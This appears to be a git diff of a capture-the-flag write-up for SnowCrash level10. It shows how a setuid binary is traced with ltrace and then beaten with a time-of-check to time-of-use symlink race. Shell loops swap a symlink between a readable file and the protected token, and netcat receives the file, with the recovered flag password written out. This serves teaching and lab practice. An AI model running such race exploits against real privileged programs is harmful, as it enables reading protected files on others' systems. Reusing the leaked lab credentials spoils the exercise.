@@ -34,7 +34,7 @@ The executable needs more arguments passed by us (`file`, `host`).
 Let's try it out with `token`:
 
 ```shell
-level10@SnowCrash:~$ ltrace ./level10 token 10.12.18.112
+level10@SnowCrash:~$ ltrace ./level10 token 127.0.0.1
 __libc_start_main(0x80486d4, 3, 0xbffff7a4, 0x8048970, 0x80489e0 <unfinished ...>
 access("token", 4)                                                             = -1
 printf("You don't have access to %s\n", "token"You don't have access to token
@@ -42,28 +42,83 @@ printf("You don't have access to %s\n", "token"You don't have access to token
 +++ exited (status 31) +++
 ```
 
+**<<<----- not sure about the permissions part**
+
 We can see that `access` is checking for the **mode 4**, which includes `R_OK`(read), `W_OK` (write), and `X_OK` (exeucute). [[xxx]](https://man7.org/linux/man-pages/man2/access.2.html) We only have the permissions for read and write, which is equal to **mode 3**.
 
-script1: 
+**---->>> now hennes part**
+
+We can see that `access is checking for **mode 4**, which means we need `R_OK` (read) permissions on the file. But since we don't have any permissions on `token` we can't run the program with it.
+
+Let's create a file where we have read permissions
+
+```shell
+echo banana > /tmp/file
+```
+
+and rerun the binary with it. 
+
+```shell
+level10@SnowCrash:~$ ltrace ./level10 /tmp/file 127.0.0.1
+__libc_start_main(0x80486d4, 3, 0xbffff774, 0x8048970, 0x80489e0 <unfinished ...>
+access("/tmp/file", 4)                                                                  = 0
+printf("Connecting to %s:6969 .. ", "127.0.0.1")                                   = 37
+fflush(0xb7fd1a20Connecting to 127.0.0.1:6969 .. )                                                                      = 0
+socket(2, 1, 0)                                                                         = 3
+inet_addr("127.0.0.1")                                                             = 0x15b2a8c0
+htons(6969, 1, 0, 0, 0)                                                                 = 14619
+connect(3, 0xbffff6bc, 16, 0, 0)                                                        = -1
+printf("Unable to connect to host %s\n", "127.0.0.1"Unable to connect to host 127.0.0.1
+)                              = 41
+exit(1 <unfinished ...>
++++ exited (status 1) +++
+```
+As we can't connect to the host, we need to run something to actually connect to on `port 6969` as the `fflush`call shows us. Let's open a new TTY and run `netcat` in listen mode on 6969 there and rerun the binary. 
+
+```shell
+on TTY2 --->
+level10@SnowCrash:~$ nc -l 6969
+.*( )*.
+banana
+
+on TTY1 -->
+level10@SnowCrash:~$ ./level10 /tmp/file 127.0.0.1
+Connecting to 127.0.0.1:6969 .. Connected!
+Sending file .. wrote file!
+```
+
+Great, we receive the contents of the `file`! Now we only need to be able to access `token`. Using `man access` we learn about a race condition vulnerability called `time-of-check to time-of-use` as well as the fact that symbolic links are always being dereferenced. [[xxx](https://en.wikipedia.org/wiki/Time-of-check_to_time-of-use)] Let's create a script that moves a symbolic link between `file` and `token`.
 
 ```shell
 while true; do
-ln -sf /tmp/henne/file /tmp/henne/link
-ln -sf ~/token /tmp/henne/link
+ln -sf /tmp/file /tmp/link
+ln -sf ~/token /tmp/link
 done
 ```
 
-script2:
+Let's run this script in our first TTY and create a second script to launch the `level10` binary in a loop on our second TTY. 
 
 ```shell
 while true; do
-~/level10 /tmp/henne/link 10.12.18.112
+~/level10 /tmp/link 127.0.0.1
 done
 ```
 
-token: feulo4b72j7edeahuete3no7c
+Now we need to open a third TTY, where we run `netcat` and keep listening after a successful connection. 
 
-pw for flag10: woupa2yuojeeaaed06riuj63c
+```shell
+level10@SnowCrash:~$ nc -lk 6969
+[...]
+.*( )*.
+banana
+.*( )*.
+banana
+.*( )*.
+woupa2yuojeeaaed06riuj63c
+[...]
+```
+
+There is our password for _flag10_ where we can run `getflag`!
 
 ***
 
